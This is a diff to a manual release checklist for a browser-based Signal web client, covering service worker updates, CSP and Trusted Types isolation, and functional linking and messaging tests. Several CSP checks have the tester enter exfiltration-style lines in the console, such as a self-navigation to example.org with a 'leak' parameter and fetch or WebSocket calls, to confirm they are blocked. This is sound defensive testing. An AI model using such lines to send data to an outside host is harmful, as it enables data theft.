@@ -178,25 +178,39 @@ If one fails, do not ship: fix it, or document the gap here and in the README.
    The open app shows the integrity alert and refuses to unlock.
 6. Downgrade: serve an older correctly signed release. The installed client keeps
    the newer one.
+7. The worker's own requests are served by the service worker too: in the
+   Network panel (or the worker's DevTools), `worker.js`, `protocol.js`,
+   `worker-logic.js`, `core/signal_web_core.js`, `core/snippets/**/idb.js`
+   and `core/signal_web_core_bg.wasm` all show "from ServiceWorker".
+8. Legitimate update N → N+1 with the app open: publish a correctly signed
+   N+1. No integrity alert appears; the open tabs keep running N and switch
+   to N+1 only after all signal-web tabs were closed and the app reopened
+   (the footer shows the new version).
+9. Open `/index.html` directly while installed, and Shift+Reload `/`, then
+   reload normally. Each time the app appears; no reload loop, no stall on
+   "Verifying and installing…".
+10. Fresh install over DevTools "Slow 3G" through the Caddy reverse proxy
+    completes (the large `signal_web_core_bg.wasm` is not cut off), and the
+    app loads.
 
 **B. CSP, Trusted Types, isolation**
-7. The console shows no CSP violations during install, create/unlock, linking,
-   receiving and sending. Warnings about unknown Permissions-Policy features or
-   the `webrtc` directive are expected.
-8. Trusted Types (Chrome): the renderer iframe mounts (policy
-   `signal-web-srcdoc`), the core worker starts and `register('/sw.js')` works
-   (policy `signal-web-script-url`). Then run
-   `document.body.innerHTML = '<b>x</b>'` in the shell console. It must throw.
-9. Worker + wasm under COOP/COEP: the core loads (no "could not load the core"
-   error). `'wasm-unsafe-eval'` covers WebAssembly compilation.
-   `connect-src 'self'` must allow the same-origin `wss://…/tunnel`
-   (status pill connects).
-10. The renderer CSP is enforced. In the renderer frame's console (pick the
+11. The console shows no CSP violations during install, create/unlock, linking,
+    receiving and sending. Warnings about unknown Permissions-Policy features or
+    the `webrtc` directive are expected.
+12. Trusted Types (Chrome): the renderer iframe mounts (policy
+    `signal-web-srcdoc`), the core worker starts and `register('/sw.js')` works
+    (policy `signal-web-script-url`). Then run
+    `document.body.innerHTML = '<b>x</b>'` in the shell console. It must throw.
+13. Worker + wasm under COOP/COEP: the core loads (no "could not load the core"
+    error). `'wasm-unsafe-eval'` covers WebAssembly compilation.
+    `connect-src 'self'` must allow the same-origin `wss://…/tunnel`
+    (status pill connects).
+14. The renderer CSP is enforced. In the renderer frame's console (pick the
     `about:srcdoc` context): `fetch('https://example.org')` and
     `new WebSocket('wss://example.org')` are blocked, and so is
     `new RTCPeerConnection()` where `webrtc 'block'` is supported.
     `document.createElement('script')` with inline text does not run.
-11. **Renderer self-navigation (exfiltration).** Run
+15. **Renderer self-navigation (exfiltration).** Run
     `location.href = "https://example.org/?leak=1"` in the renderer frame's
     console. Pass: the navigation is blocked (CSP violation in the console) and
     the Network panel shows **no** request to example.org. Also try
@@ -205,23 +219,44 @@ If one fails, do not ship: fix it, or document the gap here and in the README.
     the latter must fail.
     Record the result for each browser here. See "What `frame-src 'none'` does
     and does not cover" below.
-12. The shell cannot be framed: an `<iframe src="https://your-origin/">` on
+16. The shell cannot be framed: an `<iframe src="https://your-origin/">` on
     another site stays empty (`frame-ancestors 'none'`).
+17. `/tunnel` carries binary WebSocket frames only (DevTools → Network → the
+    `/tunnel` request → Messages: no text frames), and the relay logs
+    (`docker logs`) show hosts, ports and open/close events, never payload
+    bytes or message content.
 
 **C. Functional**
-13. Create a passphrase, link from the phone by QR code, and receive a message.
+18. Create a passphrase, link from the phone by QR code, and receive a message.
     Send a message by button and by Enter. Open a link: the confirm dialog shows
     the full URL, and it opens with `noopener`. The renderer uses no `<form>`,
     because the sandbox lacks `allow-forms`.
-14. A second tab shows "open in another tab" and does not connect.
-15. Lock, reload, unlock: history is still there, and a wrong passphrase is
+19. A second tab shows "open in another tab" and does not connect.
+20. Lock, reload, unlock: history is still there, and a wrong passphrase is
     rejected.
+21. Lock while the QR code is shown, then unlock again: a new, working QR
+    code appears. Scanning the *old* code on the phone links nothing (the
+    phone reports an error or times out, no new linked device remains).
+22. Unlink this browser from the phone (Settings → Linked devices): the app
+    shows "This device was removed from your Signal account; local data was
+    wiped." above "Create a passphrase", and DevTools → Application →
+    IndexedDB holds no signal-web data.
+23. Drop the network for 2 minutes (DevTools offline, or Wi-Fi off) while
+    messages are sent to this account: the pill shows offline, then recovers
+    by itself, and each message appears exactly once.
+24. Leave the QR code open for more than 3 minutes, then scan: it links, or
+    the screen clearly offers a new code and the retry works.
+25. A message from a contact never seen before opens a new chat; reply works.
+    A group chat shows no working composer ("Sending to groups arrives in a
+    later version.").
+26. Argon2id (64 MiB) create and unlock complete on a low-memory phone, in
+    both Safari (iOS) and Chrome (Android), without the tab being killed.
 
 ### What `frame-src 'none'` does and does not cover
 
 - **The renderer still loads.** It is an `iframe` whose document comes from
   `srcdoc`. Its URL is `about:srcdoc`, which browsers do not fetch, and current
-  browsers do not apply `frame-src` to it. This is the reason check 11 asks
+  browsers do not apply `frame-src` to it. This is the reason check 15 asks
   first whether the renderer appears at all.
 - **Self-navigation by a compromised renderer.** The `navigate-to` directive was
   removed from CSP, so no header can directly forbid a frame from navigating
@@ -230,7 +265,7 @@ If one fails, do not ship: fix it, or document the gap here and in the README.
   `default-src 'none'`, from which `frame-src` falls back. Which policy a browser
   checks for a frame's self-initiated navigation (the initiator's or the
   parent's) has varied between implementations and spec revisions. **We do not
-  claim this is blocked until check 11 has passed in each browser.** If a browser
+  claim this is blocked until check 15 has passed in each browser.** If a browser
   lets it through, a compromised renderer can leak what it displays (message
   text it was sent, never keys) in a URL to an attacker's server. It still
   cannot reach the worker, the keys or the store.
